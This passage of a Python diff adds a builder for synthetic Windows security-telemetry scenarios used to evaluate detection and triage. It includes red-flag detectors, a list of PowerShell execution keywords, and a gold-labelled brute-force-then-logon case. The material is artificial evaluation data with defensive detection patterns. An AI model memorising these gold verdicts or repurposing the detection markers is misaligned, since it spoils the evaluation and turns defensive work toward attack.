@@ -1,0 +1,1420 @@
+"""Builds the five E2 scenario DRAFTS, revision v4 (design revision 4.2), for independent review.
+
+Status: DEVELOPMENT / POLICY-VALIDATION CASES under the approved option A. They are NOT confirmatory held-out data: they were
+written together with the policies, and the deterministic baseline D0 reproduces every expected verdict. v0, v1, v2 and v3 (and
+their builders) are kept unchanged; this builder verifies their hashes before doing anything.
+
+    python -I evaluation/scenarios/drafts_for_review/build_drafts_v4.py             # build; refuses to overwrite a different file
+    python -I evaluation/scenarios/drafts_for_review/build_drafts_v4.py --check     # rebuild in memory, verify the file is identical
+    python -I evaluation/scenarios/drafts_for_review/build_drafts_v4.py --selftest  # negative + positive validator tests (temp dir only)
+    python -I evaluation/scenarios/drafts_for_review/build_drafts_v4.py --audit-doc # read-only consistency audit of the design doc
+    python -I evaluation/scenarios/drafts_for_review/build_drafts_v4.py --force     # overwrite v4 deliberately
+
+What a passing build means - and does NOT mean:
+  * it means every event validates against the unchanged aegis.security.schemas.NormalizedEvent with no silent field loss; record
+    identities and raw-record hashes are unique; groups/context records partition the events; every reference resolves within the
+    same scenario; labels and gold enums are valid; every context-record field carries a declared provenance (documented source,
+    assumption, AEGIS-derived value or synthetic schema); no ConfigMgr field is claimed native unless Microsoft documents it; every
+    hash field is AEGIS-derived and recomputes; no script identifier/hash is presented as a ConfigMgr field; a ConfigMgr script NAME
+    is never used as an identity (duplicate names are permitted); and the deterministic facts each hand-written justification relies
+    on are recomputed and asserted.
+  * --audit-doc means only that the design document's decision table, consistency matrix and drafts agree with one another and with
+    the stated invariants, and that no superseded policy version is referenced. It is a document consistency check.
+  * it does NOT mean that PROV/CTX/AGG/COMP/TRIAGE/DL are implemented or tested. The helpers below are draft-validation fact
+    checks; they compute no verdict. Gold verdicts are hand-derived and recorded with their derivation path.
+"""
+from __future__ import annotations
+
+import argparse
+import base64
+import copy
+import hashlib
+import ipaddress
+import json
+import re
+import sys
+import tempfile
+from datetime import datetime, timedelta
+from pathlib import Path, PureWindowsPath
+
+ROOT = Path(__file__).resolve().parents[3]
+sys.path.insert(0, str(ROOT))
+
+from aegis.security.process_analysis import command_features, decode_encoded_command  # noqa: E402
+from aegis.security.schemas import NormalizedEvent  # noqa: E402
+
+HERE = Path(__file__).resolve().parent
+OUT = HERE / "qwen_roles_drafts_v4.json"
+DESIGN_DOC = ROOT / "docs" / "experiment_design_qwen_roles.md"
+PRIOR = {"qwen_roles_drafts_v0.json": "234d9b8174b72a8c", "qwen_roles_drafts_v1.json": "f6d0e7d75b002935",
+         "qwen_roles_drafts_v2.json": "b412fc297923c6e8", "qwen_roles_drafts_v3.json": "242676290d5398e7"}
+POLICY_VERSIONS = {"provenance": "PROV-1.1", "context": "CTX-1.2", "aggregation": "AGG-2.2", "compromise": "COMP-1.2",
+                   "triage": "TRIAGE-2.2", "deterministic_labeller": "DL-2.0", "status": "proposed; not implemented; not frozen"}
+PS = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+CCM = r"C:\Windows\CCM\CcmExec.exe"
+FIELDS = set(NormalizedEvent.model_fields)
+
+TAXONOMY = {
+    "malicious_indicative": ["brute_force_authentication", "credential_dumping", "obfuscated_command",
+                             "command_interpreter_execution", "ingress_tool_transfer", "scheduled_task_persistence",
+                             "local_account_creation", "account_privilege_change", "remote_service_lateral_movement",
+                             "registry_run_key_persistence", "service_creation", "log_clearing_or_defense_impairment",
+                             "signed_binary_proxy_execution", "wmi_execution", "malicious_document_execution",
+                             "known_malicious_indicator"],
+    "benign_indicative": ["trusted_signed_software", "sanctioned_admin_activity", "normal_user_activity"],
+    "non_committal": ["unknown_behaviour", "insufficient_information"],
+}
+LABELS = {l for v in TAXONOMY.values() for l in v}
+VERDICTS = {"malicious", "benign", "insufficient_evidence", "conflicting"}
+COMPROMISE = {"none_observed", "attempted", "probable", "confirmed", "undetermined"}
+TRIAGE = {"critical", "high", "medium", "low"}
+CONTEXT_KINDS = {"change_record", "threat_intel_match", "telemetry_gap", "telemetry_inventory", "endpoint_reference",
+                 "configmgr_script_approval", "configmgr_script_status", "agent_activity_log", "approved_script_content"}
+CONFIGMGR_KINDS = {"configmgr_script_approval", "configmgr_script_status", "agent_activity_log"}
+REQUIRED_SECTIONS = ("gold", "telemetry_groups", "context_records", "context_applicability", "expected_indicators",
+                     "expected_red_flags", "activity_states", "aggregation_path", "compromise_path", "triage_path",
+                     "evidence_for", "evidence_against", "telemetry_gaps", "what_would_change", "alternative_outcomes",
+                     "label_sensitivity", "changes_from_v3", "events")
+HASH_FIELD = re.compile(r"(sha256|sha1|md5|hash)", re.I)
+SCRIPT_ID_FIELD = re.compile(r"(guid|script_?id|script_?hash|script_?version)", re.I)
+
+# ---- field provenance for synthetic context records (D-12: never misrepresent a source) ---------------------------------
+CM_SCRIPTS = "https://learn.microsoft.com/en-us/intune/configmgr/apps/deploy-use/create-deploy-scripts"
+CM_LOGS = "https://learn.microsoft.com/en-us/intune/configmgr/core/plan-design/hierarchy/log-files"
+PROVENANCE_PREFIXES = ("documented:", "assumed:", "aegis_derived:", "synthetic_schema:")
+# ConfigMgr fields that the two Microsoft pages above actually document (verified 2026-11-30). Anything else on a ConfigMgr
+# record must be marked assumed / aegis_derived. ScriptGuid and ScriptHash are NOT documented for Scripts.log.
+CONFIGMGR_DOCUMENTED = {
+    "configmgr_script_approval": {"approval_state", "author", "approver", "script_name"},
+    "configmgr_script_status": {"client_operation_id", "exit_code", "output_format"},
+    "agent_activity_log": set(),
+    # the cited page does not document that approvers can view or export the script text, so nothing here is "documented"
+    "approved_script_content": set(),
+}
+
+NON_PUBLIC = [ipaddress.ip_network(n) for n in ("10.0.0.0/8", "172.16.0.0/12", "192.168.0.0/16", "127.0.0.0/8",
+                                                 "169.254.0.0/16", "::1/128", "fc00::/7", "fe80::/10")]
+USER_WRITABLE = ("\\users\\public\\", "\\appdata\\", "\\temp\\", "\\programdata\\")
+SCRIPT_OR_EXE = (".ps1", ".exe", ".dll", ".bat", ".cmd", ".vbs", ".js", ".hta", ".scr")
+OFFICE = {"winword.exe", "excel.exe", "powerpnt.exe", "outlook.exe", "onenote.exe", "mspub.exe"}
+INTERPRETERS = {"powershell.exe", "pwsh.exe", "cmd.exe", "wscript.exe", "cscript.exe", "mshta.exe"}
+EXECUTE_MARKERS = ("iex", "invoke-expression", "& '", '& "', "start-process", "-file ")
+
+
+# ------------------------------------------------------------------------------------------------ basic helpers
+def is_public(ip: str) -> bool:
+    a = ipaddress.ip_address(ip)
+    return not any(a in n for n in NON_PUBLIC)
+
+
+def b64ps(s: str) -> str:
+    return base64.b64encode(s.encode("utf-16-le")).decode()
+
+
+def ts(s: str) -> datetime:
+    return datetime.fromisoformat(s.replace("Z", "+00:00"))
+
+
+def base(p) -> str:
+    return PureWindowsPath(p or "").name.lower()
+
+
+def sha(s: str) -> str:
+    return hashlib.sha256(s.encode("utf-8")).hexdigest()
+
+
+def check_event(e: dict) -> dict:
+    """Schema validation + silent-field-loss detection (extra keys, round-trip alteration, timezone)."""
+    extra = set(e) - FIELDS
+    assert not extra, f"{e.get('event_uid')}: keys outside NormalizedEvent would be dropped silently: {sorted(extra)}"
+    m = NormalizedEvent.model_validate(e)
+    back = m.model_dump(mode="json", exclude_unset=True)
+    if "timestamp" in e:
+        assert m.timestamp is not None and m.timestamp.tzinfo is not None, f"{e['event_uid']}: timestamp lacks a timezone (malformed)"
+        assert m.timestamp == ts(e["timestamp"]), f"{e['event_uid']}: timestamp altered"
+        back["timestamp"] = e["timestamp"]
+    assert back == e, f"{e['event_uid']}: schema round trip altered the event: {back} != {e}"
+    return e
+
+
+def ev(ds: str, n: int, t: str, **kw) -> dict:
+    return check_event({"event_uid": f"{ds}:{n}", "dataset": ds, "record_ref": f"{ds}.jsonl#{n}", "timestamp": t, **kw})
+
+
+def by_uid(evs):
+    return {e["event_uid"]: e for e in evs}
+
+
+# ------------------------------------------------------------------------------------------------ PROV-1.1 identities
+# Three separate identities: EVENT-RECORD identity (which log record), PROCESS identity (which process instance) and
+# BEHAVIOUR-ORIGIN identity (provenance root). They are never substituted for one another.
+def raw_record_hash(e: dict) -> str:
+    """Canonical raw-record hash: every field except ingestion bookkeeping (event_uid, record_ref, dataset)."""
+    core = {k: v for k, v in e.items() if k not in ("event_uid", "record_ref", "dataset")}
+    return hashlib.sha256(json.dumps(core, sort_keys=True, ensure_ascii=False).encode("utf-8")).hexdigest()
+
+
+def event_record_identity(e: dict):
+    """Windows: (computer, channel, provider, EventRecordID) - EventRecordID alone is never an identity (counters are per
+    channel per computer and restart after a log clear). Non-Windows records: (provider, source record id or record_ref)."""
+    rid = (e.get("metadata") or {}).get("EventRecordID")
+    if rid is not None:
+        return ("win", (e.get("hostname") or "").lower(), e.get("channel"), e.get("provider"), rid)
+    return ("src", e.get("provider"), (e.get("metadata") or {}).get("source_record_id") or e.get("record_ref"))
+
+
+def duplicate_status(a: dict, b: dict) -> str:
+    """distinct | duplicate (same identity + same raw hash, or same raw hash without a native identity) | collision."""
+    same_id = event_record_identity(a) == event_record_identity(b) and event_record_identity(a)[0] == "win"
+    same_raw = raw_record_hash(a) == raw_record_hash(b)
+    if same_id and same_raw:
+        return "duplicate"
+    if same_id and not same_raw:
+        return "collision"           # e.g. counter restart after a log clear: keep both, flag, never merge silently
+    if same_raw and event_record_identity(a)[0] == "src":
+        return "duplicate"           # re-ingestion of a record that has no native identity
+    return "distinct"
+
+
+def process_identity(e: dict, evs: list) -> str | None:
+    """Sysmon ProcessGuid when present; else host+PID+start time+image of the latest preceding creation record of that PID with a
+    matching image (PID-reuse guard); else an explicitly UNANCHORED identity. PID alone is never an identity."""
+    if e.get("process_id") is None:
+        return None
+    g = (e.get("metadata") or {}).get("ProcessGuid")
+    if g:
+        return f"{e.get('hostname')}|guid:{g}"
+    cands = [c for c in evs if c.get("category") == "process_creation" and c.get("hostname") == e.get("hostname")
+             and c.get("process_id") == e.get("process_id") and ts(c["timestamp"]) <= ts(e["timestamp"])
+             and base(c.get("process_name")) == base(e.get("process_name"))]
+    if cands:
+        c = max(cands, key=lambda x: (ts(x["timestamp"]), x["event_uid"]))
+        return f"{c['hostname']}|pid:{c['process_id']}|start:{c['timestamp']}|{base(c.get('process_name'))}"
+    return f"{e.get('hostname')}|pid:{e.get('process_id')}|UNANCHORED|{base(e.get('process_name'))}"
+
+
+def same_process_start(a: dict, b: dict) -> bool:
+    """Merge rule for a Security 4688 record and a Sysmon 1 record (PROV-1.1 §5.1): same computer; 4688 NewProcessId == Sysmon
+    ProcessId; same image path (case-insensitive); 4688 creator ProcessId == Sysmon ParentProcessId; equal command lines when
+    both carry one; |dt| <= 2 s. Ambiguity (more than one candidate) is handled by the caller: no merge."""
+    pair = {a.get("event_id"), b.get("event_id")}
+    if pair != {4688, 1}:
+        return False
+    return ((a.get("hostname") or "").lower() == (b.get("hostname") or "").lower()
+            and a.get("process_id") == b.get("process_id")
+            and (a.get("process_name") or "").lower() == (b.get("process_name") or "").lower()
+            and a.get("parent_process_id") == b.get("parent_process_id")
+            and (not a.get("command_line") or not b.get("command_line") or a["command_line"] == b["command_line"])
+            and abs(ts(a["timestamp"]) - ts(b["timestamp"])) <= timedelta(seconds=2))
+
+
+def creation_of(pi: str, evs: list):
+    for c in evs:
+        if c.get("category") == "process_creation" and process_identity(c, evs) == pi:
+            return c
+    return None
+
+
+def entailed(e: dict, evs: list) -> bool:
+    """A network/file record is a direct consequence of its process's command when the destination or path appears literally
+    in the plain or decoded command of the same process instance."""
+    c = creation_of(process_identity(e, evs), evs)
+    if not c or not c.get("command_line"):
+        return False
+    text = (c["command_line"] + " " + (decode_encoded_command(c["command_line"]) or "")).lower()
+    if e.get("dest_ip"):
+        return e["dest_ip"].lower() in text
+    tgt = str((e.get("metadata") or {}).get("TargetFilename", "")).lower()
+    return bool(tgt) and tgt in text
+
+
+def partial_decode_prefix(cmd: str) -> str:
+    tok = cmd.split("-EncodedCommand", 1)[1].strip().split()[0]
+    n = (len(tok) // 4) * 4
+    raw = base64.b64decode(tok[:n])
+    return raw[: len(raw) // 2 * 2].decode("utf-16-le")
+
+
+# ------------------------------------------------------------------------------------------------ CTX-1.2 fact helpers
+def runtime_content(proc: dict):
+    """Runtime evidence of the content that actually executed: the decoded -EncodedCommand text of THIS process instance.
+    (A PowerShell 4104 script-block record would be the documented alternative; none is used in the drafts.) None when the
+    executed content is not visible in telemetry - e.g. a script launched from a file whose text is not logged."""
+    return decode_encoded_command(proc.get("command_line") or "")
+
+
+REQUIRED_DIMENSIONS = ("status", "host", "time", "mechanism", "principal", "action", "independent_telemetry")
+
+
+def change_applicability(change: dict, proc: dict, approvals=(), statuses=(), contents=()) -> tuple[str, dict]:
+    """Per-dimension applicability of a change record to a PROCESS behaviour instance (CTX-1.2).
+
+    Required dimensions take match | mismatch | undeclared | not_observable | defective; an undeclared or not-observable required
+    dimension is never a wildcard (-> PARTIAL). Exact action identity for script content is established ONLY by
+        AEGIS-derived SHA-256 of the runtime-visible executed content  ==  AEGIS-derived SHA-256 of the approved content export
+    where the export is reached through the change record's attachment reference (never through a script name). ConfigMgr approval
+    and status records are CORROBORATING: they are linkable only by script name (duplicate names are permitted, and no script
+    identifier or hash is documented), so they can contradict but can never supply exact identity."""
+    m = change["metadata"]
+    d = {"status": "match" if m.get("status") == "approved" else "mismatch",
+         "host": "match" if proc.get("hostname") in (m.get("scope_hosts") or []) else "mismatch",
+         "time": "match" if ts(m["window_start"]) <= ts(proc["timestamp"]) <= ts(m["window_end"]) else "mismatch"}
+    imgs = m.get("mechanism_images")
+    d["mechanism"] = "undeclared" if imgs is None else (
+        "match" if base(proc.get("parent_process")) in imgs or base(proc.get("process_name")) in imgs else "mismatch")
+    prn = m.get("scope_principals")
+    d["principal"] = "undeclared" if prn is None else ("match" if proc.get("username") in prn else "mismatch")
+    # R-7: the context record and the agreeing telemetry must come from different providers
+    # (same provider = no independent agreement is observable -> PARTIAL, never FULL)
+    d["independent_telemetry"] = "match" if proc.get("provider") and proc.get("provider") != change.get("provider") else "not_observable"
+    acts = m.get("approved_actions")
+    linked = None
+    if acts is None:
+        d["action"] = "undeclared"
+    else:
+        results = []
+        for a in acts:
+            if a.get("installer_image"):
+                results.append(("match" if base(proc.get("process_name")) == a["installer_image"] else "mismatch", a))
+                continue
+            ref = a.get("approved_content_ref")
+            exp = [c for c in contents if c["metadata"].get("attachment_id") == ref
+                   and c["metadata"].get("attached_to_change") == m.get("change_id")] if ref else []
+            if len(exp) != 1 or sha(exp[0]["metadata"]["script_text"]) != exp[0]["metadata"]["script_text_sha256_derived"] \
+                    or exp[0]["metadata"]["script_text_sha256_derived"] != a.get("content_sha256_derived"):
+                results.append(("defective", a))       # approved content missing, ambiguous or hash not reproducible
+                continue
+            executed = runtime_content(proc)
+            if executed is None:
+                results.append(("not_observable", a))  # the content that ran is not visible: no exact link is possible
+                continue
+            results.append(("match" if sha(executed) == a["content_sha256_derived"] else "mismatch", a))
+        order = ("match", "defective", "not_observable", "mismatch")
+        best = min(results, key=lambda r: order.index(r[0])) if results else ("mismatch", None)
+        d["action"], linked = best
+    if linked and linked.get("configmgr_script_name"):
+        name = linked["configmgr_script_name"]
+        ap = [a for a in approvals if a["metadata"].get("script_name") == name]
+        d["product_approval_corroborating"] = (
+            "not_observable" if not ap else
+            "name_consistent_not_exact" if any(a["metadata"]["approval_state"] == "Approved"
+                                               and a["metadata"]["approver"] != a["metadata"]["author"] for a in ap)
+            else "mismatch")                           # no record of that name is Approved by a non-author
+        d["same_name_approval_records"] = len(ap)
+        st = [s for s in statuses if s["metadata"].get("device") == proc.get("hostname") and s["metadata"].get("script_name") == name
+              and ts(m["window_start"]) <= ts(s["timestamp"]) <= ts(m["window_end"])]
+        d["operation_record_corroborating"] = "not_observable" if not st else "recorded_name_only_not_linkable"
+    req = [d[k] for k in REQUIRED_DIMENSIONS]
+    if d["status"] == "mismatch":
+        return "NOT_APPROVED", d
+    if "mismatch" in (d["host"], d["time"], d["mechanism"]):
+        return "UNRELATED", d
+    if "defective" in req:
+        return "DEFECTIVE", d
+    if "mismatch" in req or d.get("product_approval_corroborating") == "mismatch":
+        return "CONTRADICTED", d
+    if "undeclared" in req or "not_observable" in req:
+        return "PARTIAL", d
+    return "FULL", d
+
+
+def endpoint_list_applicability(ref: dict, net: dict, proc: dict, max_age_days: int = 90) -> tuple[str, dict]:
+    """D-5: a vendor list applies only if authentic (official vendor source with recorded retrieval + document hash), current
+    (covers the observed version AND published <= max_age_days before the event), and applicable (publisher, process); then the
+    destination must be listed exactly."""
+    m, pm = ref["metadata"], proc.get("metadata") or {}
+    ver = ".".join(str(pm.get("FileVersion", "")).split(".")[:2])
+    age = (ts(net["timestamp"]) - ts(m["list_version"] + "T00:00:00Z")).days
+    d = {"authentic": "match" if m.get("source") == "vendor_official" and m.get("retrieved_at") and m.get("document_sha256") else "mismatch",
+         "publisher": "match" if m.get("publisher") == pm.get("Publisher") and pm.get("SignatureStatus") == "Valid" else "mismatch",
+         "process": "match" if m.get("process") == base(net.get("process_name")) else "mismatch",
+         "version_current": "match" if ver in (m.get("covers_versions") or []) and 0 <= age <= max_age_days else "mismatch"}
+    if "mismatch" in d.values():
+        return "NOT_COVERING", d
+    d["destination_exact"] = "match" if net.get("dest_ip") in m.get("endpoints", []) else "mismatch"
+    return ("FULL" if d["destination_exact"] == "match" else "CONTRADICTED"), d
+
+
+VETTED = {"vetted_commercial", "isac", "internal"}
+
+
+def ti_tier(ti: dict, observed: dict) -> tuple[str, float, str | None]:
+    """TI tier (high|medium|low) and, for medium, its grade (R-4):
+      corroboration_grade - vetted source AND shared_infrastructure explicitly False: may contribute to M / corroborate an SP;
+      unverified          - community/unverified source, or sharing unknown: blocks benign and raises triage, never contributes to M.
+    Age in real days (no flooring), last_seen at/after the event = 0; defective records -> low."""
+    m = ti.get("metadata") or {}
+    try:
+        exact = m["match_type"] == "exact" and m["indicator"] == observed["dest_ip"]
+        relevant = m["matched_on"] == "observed_connection" and m["matched_event"] == observed["event_uid"]
+        age = max(0.0, (ts(observed["timestamp"]) - ts(m["last_seen"] + "T00:00:00Z")).total_seconds() / 86400)
+        conf, rel, shared = m["confidence"], m["source_reliability"], m["shared_infrastructure"]
+    except (KeyError, TypeError, ValueError):
+        return "low", float("nan"), None
+    if exact and relevant and age <= 30 and conf == "high" and rel in VETTED and shared is False:
+        return "high", round(age, 2), None
+    if exact and relevant and age <= 90 and conf in {"medium", "high"} and shared is not True:
+        grade = "corroboration_grade" if rel in VETTED and shared is False else "unverified"
+        return "medium", round(age, 2), grade
+    return "low", round(age, 2), None
+
+
+def red_flags(evs: list, applicable_lists=()) -> dict:
+    """RF1-RF7 per event uid with provenance roots. ExecutionPolicy Bypass / -NoProfile / -NonInteractive are never red flags.
+    RF6 uses only APPLICABLE allow-lists (a stale or non-covering list yields no RF6)."""
+    out = {}
+    for e in evs:
+        rf = []
+        pi = process_identity(e, evs)
+        proot = f"PI:{pi}" if pi else None
+        f = command_features(e.get("command_line")) if e.get("command_line") else None
+        if f and f.download_cradle:
+            rf.append(("RF1_download_cradle", proot))
+        if f and f.hidden_window:
+            rf.append(("RF2_hidden_window", proot))
+        if e.get("category") == "process_creation" and base(e.get("parent_process")) in OFFICE and base(e.get("process_name")) in INTERPRETERS:
+            rf.append(("RF3_office_parent_of_interpreter", proot))
+        if e.get("category") == "network_connection" and e.get("dest_ip") and is_public(e["dest_ip"]) and pi:
+            c = creation_of(pi, evs)
+            cf = command_features(c["command_line"]) if c and c.get("command_line") else None
+            if cf and (cf.encoded_command or cf.download_cradle):
+                rf.append(("RF4_public_destination_of_encoded_or_cradle_process", proot))
+        tgt = str((e.get("metadata") or {}).get("TargetFilename", "")).lower()
+        if e.get("category") == "file_creation" and tgt.endswith(SCRIPT_OR_EXE) and any(u in tgt for u in USER_WRITABLE):
+            rf.append(("RF5_script_or_executable_in_user_writable_path", proot if entailed(e, evs) else f"BI:{e['event_uid']}"))
+        if e.get("category") == "network_connection" and e.get("dest_ip"):
+            for ref, verdict in applicable_lists:
+                if verdict == "CONTRADICTED" and ref["metadata"]["process"] == base(e.get("process_name")):
+                    rf.append(("RF6_destination_outside_applicable_allow_list", f"OBS:{e['dest_ip']}"))
+        if rf:
+            out[e["event_uid"]] = rf
+    return out
+
+
+def rf_view(rfs: dict) -> dict:
+    return {u: [r for r, _ in v] for u, v in rfs.items()}
+
+
+def rf_roots(rfs: dict) -> list:
+    return sorted({root for v in rfs.values() for _, root in v})
+
+
+def p1_facts(evs: list, threshold: int = 10, window=timedelta(minutes=10), success_within=timedelta(minutes=30)) -> dict:
+    """P1 keys: (target host, source IP, target account), after record de-duplication. LogonType is never a key."""
+    kept, fails, succ = [], {}, []
+    for e in sorted(evs, key=lambda x: (ts(x["timestamp"]), x["event_uid"])):
+        if any(duplicate_status(e, k) == "duplicate" for k in kept):
+            continue
+        kept.append(e)
+        if e.get("category") == "auth_failure" and (e.get("metadata") or {}).get("SubStatus") in {"0xC000006A", "0xC0000064"}:
+            fails.setdefault((e["hostname"], e["source_ip"], e["username"]), []).append(e)
+        elif e.get("category") == "auth_success":
+            succ.append(e)
+    best_key, best = None, []
+    for key, fl in fails.items():
+        i = 0
+        for j in range(len(fl)):
+            while ts(fl[j]["timestamp"]) - ts(fl[i]["timestamp"]) > window:
+                i += 1
+            if j - i + 1 > len(best):
+                best_key, best = key, fl[i:j + 1]
+    res = {"p1": len(best) >= threshold, "failures_in_window": len(best), "key": best_key,
+           "window_span_s": (ts(best[-1]["timestamp"]) - ts(best[0]["timestamp"])).total_seconds() if best else None}
+    if res["p1"]:
+        last = ts(best[-1]["timestamp"])
+        s = [x for x in succ if (x["hostname"], x["source_ip"], x["username"]) == best_key
+             and timedelta(0) < ts(x["timestamp"]) - last <= success_within]
+        res.update({"p1s": bool(s), "success_uid": s[0]["event_uid"] if s else None,
+                    "success_after_last_failure_s": (ts(s[0]["timestamp"]) - last).total_seconds() if s else None,
+                    "logon_types_failures": sorted({x["metadata"]["LogonType"] for x in best}),
+                    "logon_type_success": s[0]["metadata"]["LogonType"] if s else None})
+    return res
+
+
+def concealment(f) -> list:
+    """Encoded command, hidden window, or second-level encoding in decoded text. Never -NoProfile / -NonInteractive /
+    -ExecutionPolicy Bypass. All concealment features of one command are one observation."""
+    c = []
+    if f.encoded_command:
+        c.append("encoded_command")
+    if f.hidden_window:
+        c.append("hidden_window")
+    if f.decoded_text and "frombase64string" in f.decoded_text.lower():
+        c.append("nested_base64")
+    return c
+
+
+def activity_states(proc: dict, evs: list, link=timedelta(seconds=60)) -> dict:
+    """COMP-1.2 activity states for a download command (each needs its own evidence; none implies the next)."""
+    f = command_features(proc["command_line"])
+    pi = process_identity(proc, evs)
+    text = (f.decoded_text or proc["command_line"]).lower()
+    nets = [e for e in evs if e.get("category") == "network_connection" and process_identity(e, evs) == pi
+            and e.get("dest_ip") in f.ips and timedelta(0) <= ts(e["timestamp"]) - ts(proc["timestamp"]) <= link]
+    http = [e for e in evs if e.get("category") == "proxy_http" and nets and e.get("dest_ip") == nets[0]["dest_ip"]
+            and e.get("source_ip") == nets[0].get("source_ip") and abs(ts(e["timestamp"]) - ts(nets[0]["timestamp"])) <= timedelta(seconds=5)]
+    ok_http = [e for e in http if 200 <= int(e["metadata"]["status"]) < 300 and int(e["metadata"]["bytes_received"]) > 0]
+    files = [e for e in evs if e.get("category") == "file_creation" and process_identity(e, evs) == pi and entailed(e, evs)]
+    paths = {str(e["metadata"]["TargetFilename"]).lower() for e in files}
+    exec_obs = [e for e in evs if (e.get("category") == "process_creation" and (base(e.get("process_name")) in {base(p) for p in paths}
+                                                                             or any(p in (e.get("command_line") or "").lower() for p in paths)))
+                or (e.get("category") == "powershell_scriptblock" and any(p in str(e.get("metadata", {}).get("Path", "")).lower() for p in paths))]
+    exec_obs = [e for e in exec_obs if e is not proc]
+    return {"download_requested": f.download_cradle,
+            "download_attempted": bool(nets or http), "download_attempt_uids": [e["event_uid"] for e in nets + http],
+            "transfer_confirmed": bool(ok_http), "transfer_evidence_uids": [e["event_uid"] for e in ok_http],
+            "file_written_at_entailed_path_uids": [e["event_uid"] for e in files],
+            "execution_instructed": any(m in text for m in EXECUTE_MARKERS),
+            "execution_observed": bool(exec_obs), "execution_evidence_uids": [e["event_uid"] for e in exec_obs],
+            "harmful_execution_confirmed": False,   # needs an indicator attributable to executed content; none in these drafts
+            "concealment": concealment(f), "process_identity": pi,
+            "connection_to_cradle_host_uids": [e["event_uid"] for e in nets]}
+
+
+def prov(**kw) -> dict:
+    return kw
+
+
+ITSM = "synthetic_schema: AEGIS change-record schema (not a product format)"
+
+# ================================================================================================ scenarios
+S = []
+
+# 1 ---------------------------------------------------------------------------------------- brute force + success
+ds = "v4draft01_bruteforce_success"
+WS = "DESKTOP-8F3K2LQ"
+evs = [ev(ds, i + 1, f"2026-03-14T02:{10 + (i * 10) // 60:02d}:{(i * 10) % 60:02d}Z", event_id=4625, hostname="srv07",
+          username="backupadmin", source_ip="203.0.113.88", provider="Microsoft-Windows-Security-Auditing", channel="Security",
+          category="auth_failure",
+          metadata={"EventRecordID": 880101 + i, "LogonType": 3, "Status": "0xC000006D", "SubStatus": "0xC000006A",
+                    "WorkstationName": WS, "AuthenticationPackageName": "NTLM"}) for i in range(12)]
+evs.append(ev(ds, 13, "2026-03-14T02:13:40Z", event_id=4624, hostname="srv07", username="backupadmin", source_ip="203.0.113.88",
+              provider="Microsoft-Windows-Security-Auditing", channel="Security", category="auth_success",
+              metadata={"EventRecordID": 880113, "LogonType": 10, "TargetLogonId": "0x3E7A12", "WorkstationName": WS}))
+evs.append(ev(ds, 14, "2026-03-14T02:13:41Z", event_id=4672, hostname="srv07", username="backupadmin",
+              provider="Microsoft-Windows-Security-Auditing", channel="Security", category="privilege_assigned",
+              metadata={"EventRecordID": 880114, "SubjectLogonId": "0x3E7A12", "PrivilegeList": "SeDebugPrivilege SeBackupPrivilege"}))
+U = by_uid(evs)
+fails = [e for e in evs if e["category"] == "auth_failure"]
+p1 = p1_facts(evs)
+assert p1["p1"] and p1["failures_in_window"] == 12 and p1["window_span_s"] == 110
+assert p1["key"] == ("srv07", "203.0.113.88", "backupadmin") and is_public("203.0.113.88")
+assert p1["p1s"] and p1["success_uid"] == f"{ds}:13" and p1["success_after_last_failure_s"] == 110
+assert p1["logon_types_failures"] == [3] and p1["logon_type_success"] == 10
+assert U[f"{ds}:14"]["metadata"]["SubjectLogonId"] == U[f"{ds}:13"]["metadata"]["TargetLogonId"]
+assert len({raw_record_hash(e) for e in fails}) == 12                                   # distinct records, not re-ingestion
+rf1 = red_flags(evs)
+assert not rf1
+S.append({
+    "draft_id": ds, "title": "External password guessing against an RDP-exposed server, then a successful logon of the same account",
+    "gold": {"verdict": "malicious", "compromise_assessment": "probable", "triage_priority": "critical"},
+    "telemetry_groups": [
+        {"group": "G1", "event_uids": [e["event_uid"] for e in fails], "behaviour_instance": "12 distinct authentication attempts (one key)",
+         "summary": "12x 4625 (LogonType 3, SubStatus 0xC000006A: wrong password, account exists) for backupadmin from 203.0.113.88, 110 s",
+         "expected_labels": ["brute_force_authentication"], "acceptable_labels": ["brute_force_authentication"]},
+        {"group": "G2", "event_uids": [f"{ds}:13"], "behaviour_instance": "1 successful logon",
+         "summary": "4624 LogonType 10 logon success, same account and source",
+         "expected_labels": ["insufficient_information"],
+         "acceptable_labels": ["insufficient_information", "normal_user_activity", "unknown_behaviour", "brute_force_authentication"],
+         "acceptable_labels_c3_c4": ["insufficient_information", "unknown_behaviour", "brute_force_authentication"],
+         "incorrect_labels_note": ("normal_user_activity is acceptable in C1/C2 (success seen alone) but not in C3/C4 (the summary "
+                                   "states the failures). brute_force_authentication on G2 is unsupported and carries no weight.")},
+        {"group": "G3", "event_uids": [f"{ds}:14"], "behaviour_instance": "privileges of the new logon session",
+         "summary": "4672 special privileges assigned to that logon session (same logon id)",
+         "expected_labels": ["insufficient_information"],
+         "acceptable_labels": ["insufficient_information", "unknown_behaviour", "normal_user_activity"],
+         "incorrect_labels_note": "account_privilege_change is wrong: 4672 records the privileges of an admin logon, not a change"}],
+    "context_records": [], "context_applicability": [],
+    "provenance": {"event_record_identity": "(computer, channel, provider, EventRecordID); 14 distinct identities, 14 distinct raw hashes",
+                   "auth_correlation_keys": "target host srv07 + source IP 203.0.113.88 + target account backupadmin",
+                   "logon_type_note": ("observed LogonTypes preserved (failures 3 under Network Level Authentication, success 10); "
+                                       "LogonType is recorded but never a correlation key (D-18)")},
+    "expected_indicators": [
+        {"id": "P1", "tier": "M-establishing pattern", "refs": [e["event_uid"] for e in fails], "anchor": "G1 labelled brute_force_authentication",
+         "facts": "12 de-duplicated failures, one key, span 110 s (DC: >= 10 within 10 min)"},
+        {"id": "P1S", "tier": "M-establishing pattern", "refs": [f"{ds}:13"],
+         "facts": "4624 same host + source + account, 110 s after the last failure (DC: <= 30 min)"}],
+    "expected_red_flags": rf_view(rf1),
+    "activity_states": {"logon_success_after_guessing": True, "post_logon_activity_observed": False},
+    "aggregation_path": "AGG-2.2: P1S established (anchor on G1 + deterministic correlation); no context record -> V1 malicious.",
+    "compromise_path": "COMP-1.2: outcome element 'logon success after guessing' observed, no follow-on action -> probable.",
+    "triage_path": "TRIAGE-2.2 T1 critical: unexplained P1S; compromise probable.",
+    "evidence_for": [
+        {"claim": "sustained password guessing against one existing account from one public source", "refs": [e["event_uid"] for e in fails],
+         "check": "12 failures, span 110 s, SubStatus 0xC000006A, source public (RFC 5737 stand-in)"},
+        {"claim": "the guessing source then authenticated successfully as that account", "refs": [f"{ds}:13"],
+         "check": "same host + source + account; 110 s after the last failure (02:11:50 -> 02:13:40)"},
